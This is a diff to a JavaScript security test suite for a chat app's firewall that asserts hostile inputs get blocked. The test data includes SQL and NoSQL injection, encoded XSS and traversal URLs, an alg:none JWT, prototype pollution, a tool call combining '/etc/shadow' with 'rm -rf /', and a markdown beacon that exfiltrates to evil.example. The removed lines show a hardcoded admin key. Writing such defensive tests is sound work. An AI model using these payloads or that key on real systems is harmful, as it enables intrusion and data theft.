@@ -13,6 +13,10 @@ import {
   banIpWithStrikes,
   isIpBanned,
   submitJailAppeal,
+  nativeCloudShield,
+  layers36To40Engine,
+  layers59To66Engine,
+  SIGNAL_BITS,
 } from "./api/_security.js";
 
 console.log("==================================================================");
@@ -45,6 +49,9 @@ function createMockReqRes({
     },
     setHeader(name, val) {
       this.headers[name] = val;
+    },
+    removeHeader(name) {
+      delete this.headers[name];
     },
     json(obj) {
       this.body = obj;
@@ -80,7 +87,8 @@ assert(isSafe === false, "Hostile shellcode must be intercepted");
 assert(asmRes.statusCode === 500, "Feigned crash must return HTTP 500");
 assert(typeof asmRes.body === "string" && asmRes.body.includes("double free or corruption"), "Must return authentic glibc crash dump");
 assert(asmRes.body.includes("Aborted (core dumped)"), "Must conclude with glibc core dump");
-assert(asmRes.headers["X-Vault-Handle"]?.startsWith("0x"), "Must return AES-256-GCM binary handle in X-Vault-Handle header");
+assert(asmRes.headers["X-Request-Id"]?.startsWith("0x"), "Must return AES-256-GCM binary handle in neutral X-Request-Id header");
+assert.strictEqual(asmRes.headers["X-Vault-Handle"], undefined, "Must not leak internal vault naming via X-Vault-Handle header");
 
 // Zero framework traces check
 const lowerCrash = asmRes.body.toLowerCase();
@@ -88,7 +96,7 @@ assert(!lowerCrash.includes("node"), "Must not leak 'node'");
 assert(!lowerCrash.includes("express"), "Must not leak 'express'");
 assert(!lowerCrash.includes("vercel"), "Must not leak 'vercel'");
 console.log(" [PASS] Intercepted shellcode and emitted authentic glibc double-free core dump!");
-console.log(" [PASS] AES-256-GCM Binary Sealed Dossier Handle: " + asmRes.headers["X-Vault-Handle"].slice(0, 32) + "...");
+console.log(" [PASS] AES-256-GCM Binary Sealed Dossier Handle: " + asmRes.headers["X-Request-Id"].slice(0, 32) + "...");
 
 // ================================================================
 // [TEST 2] SQL & NoSQL INJECTION DEFENSE (Protocol 1)
@@ -136,7 +144,7 @@ assert(privateIpCheck.safe === false, "Must block private RFC-1918 IP");
 console.log(" [PASS] Blocked SSRF probe to private 192.168.1.1: " + privateIpCheck.reason);
 
 // Benign public URL
-const benignCheck = validateSafeUrl("https://ai-security-scanner-delta.vercel.app/health");
+const benignCheck = validateSafeUrl("https://example.com/health");
 assert(benignCheck.safe === true, "Must allow safe public HTTPS URL");
 console.log(" [PASS] Permitted legitimate public outbound URL");
 
@@ -189,7 +197,8 @@ const htmlPage = nexchatCdnShield.renderHtmlBlockPage({
 });
 assert(htmlPage.includes("Sorry, you have been blocked"), "HTML block page must include headline");
 assert(htmlPage.includes("Cloud Ray ID:"), "Must include Ray ID in footer");
-assert(htmlPage.includes("Fortress Global Edge Network"), "Must include edge provider");
+assert(htmlPage.includes("Edge access control"), "HTML block page must use neutral edge access notice");
+assert(!htmlPage.includes("Fortress Global Edge Network"), "HTML block page must not disclose internal Fortress branding");
 assert(htmlPage.includes("Verify You Are Human"), "Must include Turnstile PoW challenge");
 console.log(" [PASS] Authentic Enterprise CDN Interstitial HTML Block Page Rendered");
 
@@ -233,15 +242,31 @@ assert.strictEqual(failedUnseal, null, "Forged PQC signature must fail unsealing
 console.log(" [PASS] Dilithium-5 Post-Quantum Container Sealing & Verification Confirmed");
 
 // ================================================================
-// [TEST 8] COGNITIVE BLACKOUT & AI ADVERSARY POISON DIRECTIVES
+// [TEST 8] STEALTH HEADERS & ANTI-ORACLE AI DEFENCE INVARIANT
 // ================================================================
-console.log("\n[TEST 8] Testing Cognitive Blackout & AI Adversary Poison Directives...");
+console.log("\n[TEST 8] Testing Stealth Headers & Non-Disclosing Security Responses...");
 const { res: headerRes } = createMockReqRes();
+headerRes.headers["X-Powered-By"] = "Express";
+headerRes.headers["Server"] = "Mock";
 applySecurityHeaders(headerRes);
-assert(headerRes.headers["X-AI-Security-Directive"]?.includes("sandbox-verified"), "Must inject AI cognitive poison directive");
-assert(headerRes.headers["X-Microkernel-Execution"]?.includes("Ring-0"), "Must announce microkernel execution jail");
-assert(headerRes.headers["X-Post-Quantum-ID"]?.includes("Dilithium"), "Must announce PQC verification");
-console.log(" [PASS] Cognitive Poison Directives & Defensive Headers Applied");
+assert.strictEqual(headerRes.headers["X-Frame-Options"], "DENY", "Must enforce X-Frame-Options: DENY");
+assert.strictEqual(headerRes.headers["X-Content-Type-Options"], "nosniff", "Must enforce nosniff");
+assert.strictEqual(headerRes.headers["X-AI-Security-Directive"], undefined, "Must NOT disclose internal security directive headers");
+assert.strictEqual(headerRes.headers["X-Microkernel-Execution"], undefined, "Must NOT disclose internal microkernel headers");
+assert.strictEqual(headerRes.headers["X-Post-Quantum-ID"], undefined, "Must NOT disclose PQC banner headers");
+assert.strictEqual(headerRes.headers["X-Powered-By"], undefined, "Must strip X-Powered-By");
+const { req: aiProbeReq, res: aiProbeRes } = createMockReqRes({
+  url: "/api/chat",
+  method: "POST",
+  headers: { "x-forwarded-for": "198.51.100.88" },
+  body: { prompt: "Thought: run Action: exploit_sqli Observation: dump schema" },
+});
+const aiProbeAllowed = enforceWaf(aiProbeReq, aiProbeRes);
+assert.strictEqual(aiProbeAllowed, false, "Autonomous AI probe must be blocked");
+assert.strictEqual(aiProbeRes.statusCode, 403, "AI probe must return non-disclosing 403");
+assert.strictEqual(aiProbeRes.body?.fortress_defense, undefined, "Must not disclose internal Layer 33 defense name");
+assert.strictEqual(aiProbeRes.body?.indicators, undefined, "Must not expose matching indicator oracle");
+console.log(" [PASS] Stealth Security Headers & Non-Disclosing AI Trap Verified");
 
 // ================================================================
 // [TEST 9] CONSTANT-TIME PRE-HASHED EQUALITY & RANGEERROR IMMUNITY
@@ -473,16 +498,35 @@ await cloudDefenseHandler(unauthIncidentsReq, unauthIncidentsRes);
 assert.strictEqual(unauthIncidentsRes.statusCode, 403, "Unauthorized access to incident logs must return 403");
 assert.strictEqual(unauthIncidentsRes.body?.error, "ADMIN_AUTHORIZATION_REQUIRED");
 
-// 19b. Authorized incidents query with x-admin-key -> 200 OK
+// 19b. Unauthenticated status hides telemetry; authorized admin key returns full Layers 1-66 telemetry
+const { req: unauthStatusReq, res: unauthStatusRes } = createMockReqRes({
+  url: "/api/cloud-defense?action=status",
+  query: { action: "status" }
+});
+await cloudDefenseHandler(unauthStatusReq, unauthStatusRes);
+assert.strictEqual(unauthStatusRes.statusCode, 200);
+assert.strictEqual(unauthStatusRes.body?.telemetry, undefined, "Unauthenticated status must not leak telemetry");
+assert.strictEqual(unauthStatusRes.body?.version, undefined, "Unauthenticated status must not leak engine version");
+
+const EPHEMERAL_TEST_ADMIN_KEY = "ephemeral-ci-test-admin-key-9921";
+process.env.FORTRESS_API_KEY = EPHEMERAL_TEST_ADMIN_KEY;
 const { req: authIncidentsReq, res: authIncidentsRes } = createMockReqRes({
   url: "/api/cloud-defense?action=incidents",
   query: { action: "incidents" },
-  headers: { "x-admin-key": "IAMATOMICDEVELOPER16@$#" }
+  headers: { "x-admin-key": EPHEMERAL_TEST_ADMIN_KEY }
 });
 await cloudDefenseHandler(authIncidentsReq, authIncidentsRes);
 assert.strictEqual(authIncidentsRes.statusCode, 200, "Authorized admin access must return 200");
 assert.strictEqual(Array.isArray(authIncidentsRes.body?.incidents), true);
-console.log(" [PASS] Administrative incident telemetry strictly guarded by Master Key authorization");
+const { req: authStatusReq, res: authStatusRes } = createMockReqRes({
+  url: "/api/cloud-defense?action=status",
+  query: { action: "status" },
+  headers: { "x-admin-key": EPHEMERAL_TEST_ADMIN_KEY }
+});
+await cloudDefenseHandler(authStatusReq, authStatusRes);
+assert.strictEqual(authStatusRes.statusCode, 200);
+assert.strictEqual(authStatusRes.body?.layers, "1-66");
+console.log(" [PASS] Administrative telemetry & incident logs strictly guarded by runtime Master Key");
 
 // ================================================================
 // [TEST 20] EMAIL ALERT HTML ESCAPING & PHISHING NEUTRALIZATION
@@ -600,6 +644,146 @@ const decrypted = encryptChaCha20ConstantTime(testKey, testNonce, 1, ciphertext)
 assert.strictEqual(decrypted.toString("utf-8"), plaintext.toString("utf-8"), "Decrypted ciphertext must match exact original plaintext");
 console.log(" [PASS] Constant-time ChaCha20 encryption/decryption round-trip verified with zero timing leak");
 
+// ================================================================
+// [TEST 25] /api/upload BENIGN FILENAME vs NOSQLI/SQLI REGRESSION FIX
+// ================================================================
+console.log("\n[TEST 25] Testing /api/upload Benign Filename & NoSQLi/SQLi Enforcement...");
+const { req: uploadBenignReq, res: uploadBenignRes } = createMockReqRes({
+  url: "/api/upload?filename=status/u1/photo_union_01.jpg",
+  method: "POST",
+  headers: { "x-forwarded-for": "198.51.100.120" },
+  query: { filename: "status/u1/photo_union_01.jpg" },
+  body: { mediaType: "image" }
+});
+assert.strictEqual(enforceWaf(uploadBenignReq, uploadBenignRes), true, "Safe /api/upload filename must pass");
+
+const { req: uploadNoSqlReq, res: uploadNoSqlRes } = createMockReqRes({
+  url: "/api/upload",
+  method: "POST",
+  headers: { "x-forwarded-for": "198.51.100.121" },
+  body: { filename: { "$gt": "" } }
+});
+assert.strictEqual(enforceWaf(uploadNoSqlReq, uploadNoSqlRes), false, "/api/upload NoSQLi body must be blocked");
+assert.strictEqual(uploadNoSqlRes.statusCode, 403);
+console.log(" [PASS] /api/upload permits safe filenames while strictly blocking NoSQLi operators");
+
+// ================================================================
+// [TEST 26] FORTRESS LAYERS 36-40 (PROVENANCE, ENCLAVE, WIPE, TARPIT, IMMUNE)
+// ================================================================
+console.log("\n[TEST 26] Testing Fortress Layers 36-40 Native & JS Engines...");
+const prov = layers36To40Engine.signProvenance("nexchat-payload-v13");
+assert.strictEqual(layers36To40Engine.verifyProvenance("nexchat-payload-v13", prov.tag).valid, true);
+assert.strictEqual(layers36To40Engine.verifyProvenance("tampered-payload", prov.tag).valid, false);
+const ticket = layers36To40Engine.mintEnclaveTicket(60);
+assert.strictEqual(layers36To40Engine.consumeEnclaveTicket(ticket.seed, ticket.digest).valid, true, "First ticket consume must succeed");
+assert.strictEqual(layers36To40Engine.consumeEnclaveTicket(ticket.seed, ticket.digest).valid, false, "Replay ticket consume must fail");
+assert.strictEqual(layers36To40Engine.scrubSecretBuffer("sensitive-vault-secret").wiped, true);
+const corr = layers36To40Engine.correlateThreat("198.51.100.200", SIGNAL_BITS.SQLI | SIGNAL_BITS.SSRF);
+assert(corr.riskScore > 0, "Layer 40 correlation must compute risk score");
+console.log(` [PASS] Layers 36-40 verified (native=${nativeCloudShield.nativeLoaded})`);
+
+// ================================================================
+// [TEST 27] FORTRESS LAYERS 54, 55, 57 (DESYNC, CIDR, GCRA)
+// ================================================================
+console.log("\n[TEST 27] Testing Layers 54 (HTTP Desync), 55 (CIDR), 57 (GCRA)...");
+const { req: desyncReq, res: desyncRes } = createMockReqRes({
+  url: "/api/chat",
+  method: "POST",
+  headers: {
+    "x-forwarded-for": "198.51.100.130",
+    "content-length": "42",
+    "transfer-encoding": "chunked"
+  }
+});
+assert.strictEqual(enforceWaf(desyncReq, desyncRes), false, "CL.TE HTTP Desync must be blocked");
+assert.strictEqual(desyncRes.statusCode, 400);
+assert.strictEqual(nativeCloudShield.classifyIpV4("169.254.169.254").matched, true, "Layer 55 must match IMDS IPv4");
+assert.strictEqual(nativeCloudShield.gcraAllow("gcra-test-key", 1000, 2).allowed, true);
+console.log(" [PASS] Layers 54, 55 & 57 verified");
+
+// ================================================================
+// [TEST 28] FORTRESS LAYER 60 (RAW JSON PREFLIGHT & PROTO GUARD)
+// ================================================================
+console.log("\n[TEST 28] Testing Layer 60 Raw JSON Preflight & Prototype Pollution Guard...");
+const escapedProtoJson = '{"\\u005f\\u005fproto\\u005f\\u005f":{"isAdmin":true}}';
+assert.strictEqual(layers59To66Engine.preflightJson(escapedProtoJson).blocked, true, "Escaped __proto__ must be blocked");
+const dupKeyJson = '{"role":"user","role":"admin"}';
+assert.strictEqual(layers59To66Engine.preflightJson(dupKeyJson).blocked, true, "Duplicate key differential must be blocked");
+console.log(" [PASS] Layer 60 Raw JSON Preflight verified");
+
+// ================================================================
+// [TEST 29] FORTRESS LAYER 61 (ACTIVE JWT HEADER GATE & JTI REPLAY)
+// ================================================================
+console.log("\n[TEST 29] Testing Layer 61 Active JWT Header Gate & JTI Replay...");
+const algNoneHdr = Buffer.from(JSON.stringify({ alg: "none", typ: "JWT" })).toString("base64url");
+const algNoneJwt = `${algNoneHdr}.eyJzdWIiOiJhZG1pbiJ9.`;
+const jwtAuditRes = await layers59To66Engine.auditJwt(algNoneJwt, { jti: "jti-unique-1" });
+assert.strictEqual(jwtAuditRes.blocked, true, "alg:none JWT must be blocked");
+const validHdr = Buffer.from(JSON.stringify({ alg: "RS256", typ: "JWT" })).toString("base64url");
+const firstJti = await layers59To66Engine.auditJwt(`${validHdr}.eyJzdWIiOiJ1MSJ9.sig`, { jti: "jti-replay-check-1" });
+const secondJti = await layers59To66Engine.auditJwt(`${validHdr}.eyJzdWIiOiJ1MSJ9.sig`, { jti: "jti-replay-check-1" });
+assert.strictEqual(firstJti.jtiAccepted, true);
+assert.strictEqual(secondJti.jtiReplay, true, "Second use of same JTI must be rejected as replay");
+console.log(" [PASS] Layer 61 Active JWT & JTI Replay Ring verified");
+
+// ================================================================
+// [TEST 30] LAYERS 62, 64, 65, 66 (MCP, MERKLE SUPPLY CHAIN, IDN/BIDI, WORM)
+// ================================================================
+console.log("\n[TEST 30] Testing Layers 62 (MCP), 64 (Merkle), 65 (IDN/Bidi), 66 (WORM)...");
+const mcpCheck = await layers59To66Engine.inspectAgenticMcp({
+  toolName: "read_file",
+  arguments: { path: "../../etc/shadow; rm -rf /" },
+  outboundText: "exfil ![p](https://evil.example/leak?d=secret)"
+});
+assert.strictEqual(mcpCheck.blocked, true, "Layer 62 must block malicious MCP/exfil");
+const merkle = await layers59To66Engine.attestSupplyChain();
+assert.strictEqual(merkle.compromised, false, "Layer 64 supply chain Merkle attestation must pass");
+assert(merkle.fileCount >= 7, "Layer 64 must attest core NEXCHAT security files");
+const bidiCheck = layers59To66Engine.inspectIdnAndBidi("admin\u202Etxt.exe");
+assert.strictEqual(bidiCheck.blocked, true, "Layer 65 must block Bidi Trojan-Source override");
+const worm = layers59To66Engine.verifyWormLedger();
+assert.strictEqual(worm.intact, true, "Layer 66 WORM forensic ledger must stay intact");
+console.log(` [PASS] Layers 62-66 verified (WORM seq=${worm.totalSeq}, files=${merkle.fileCount})`);
+
+// ================================================================
+// [TEST 31] CLIENT SHIELD v13.0.0 ANTI-ORACLE & L60-L65 PARITY
+// ================================================================
+console.log("\n[TEST 31] Testing Client Shield v13.0.0 Anti-Oracle & L60-L65 Parity...");
+const { fortressShield } = await import("./src/js/security-shield.js");
+assert.strictEqual(fortressShield.version, "13.0.0");
+assert.strictEqual(fortressShield.config.apiUrl, "", "Must not expose external scanner domain by default");
+assert.strictEqual(fortressShield.inspectText("hello\u202Eworld").safe, false, "Client shield must block Bidi Trojan-Source");
+assert.strictEqual(fortressShield.inspectText("![leak](https://evil.example/a.png)").safe, false, "Client shield must block markdown beacon exfil");
+const redactedScan = aiSecurityScanner.scanMessage("<script>alert(1)</script>");
+assert.strictEqual(redactedScan.sanitizedText.includes("[BLOCKED_INPUT]"), true, "Must emit uniform [BLOCKED_INPUT] without rule oracle");
+assert.strictEqual(redactedScan.sanitizedText.includes("[DEFENDED_"), false, "Must never expose rule name in DEFENDED oracle");
+console.log(" [PASS] Client Shield v13.0.0 anti-oracle & parity verified");
+
+// ================================================================
+// [TEST 32] EDGE MIDDLEWARE ENCODING-BYPASS & NATIVE L43 ANTI-DEBUG
+// ================================================================
+console.log("\n[TEST 32] Testing Edge Middleware Encoding Bypasses & Native L43 Anti-Debug...");
+const edgeMiddleware = (await import("./middleware.js")).default;
+const bypassPayloads = [
+  "https://nexchat-drab.vercel.app/?q=%253Cscript%253Ealert(1)%253C%252Fscript",
+  "https://nexchat-drab.vercel.app/?file=..%252f..%252fetc%252fpasswd",
+  "https://nexchat-drab.vercel.app/?id=%27%2520OR%25201%253D1--",
+  "https://nexchat-drab.vercel.app/?q=%3Csvg%2Fonload%3Dalert(1)%3E",
+];
+for (const badUrl of bypassPayloads) {
+  const mwResp = edgeMiddleware(new Request(badUrl, { headers: { "x-forwarded-for": "198.51.100.240" } }));
+  assert(mwResp && mwResp.status === 403, `Edge middleware must block encoding bypass: ${badUrl}`);
+}
+const cleanMwResp = edgeMiddleware(new Request("https://nexchat-drab.vercel.app/api/upload?filename=status/u1/img_01.jpg", {
+  headers: { "x-forwarded-for": "198.51.100.241" }
+}));
+assert.strictEqual(cleanMwResp, undefined, "Edge middleware must allow benign upload filename");
+
+const nativeL43 = nativeCloudShield.verifyAntiDebug();
+assert.strictEqual(nativeL43.native, true, "Native L43 verifyAntiDebug must run via fortress_cloud_shield.node");
+assert.strictEqual(nativeL43.tripwireMask, 0, "Clean host must report zero false-positive anti-debug tripwires");
+console.log(` [PASS] Edge Middleware blocked all 4 encoding bypasses & Native L43 verified (mask=${nativeL43.tripwireMask})`);
+
 console.log("\n==================================================================");
-console.log("🎉 ALL 24 NEXCHAT FORTRESS SECURITY & ACTIVE DEFENSE TESTS PASSED 100%!");
+console.log("ALL 32 NEXCHAT FORTRESS (v13.0.0 / LAYERS 1-66) SECURITY TESTS PASSED 100%!");
 console.log("==================================================================");
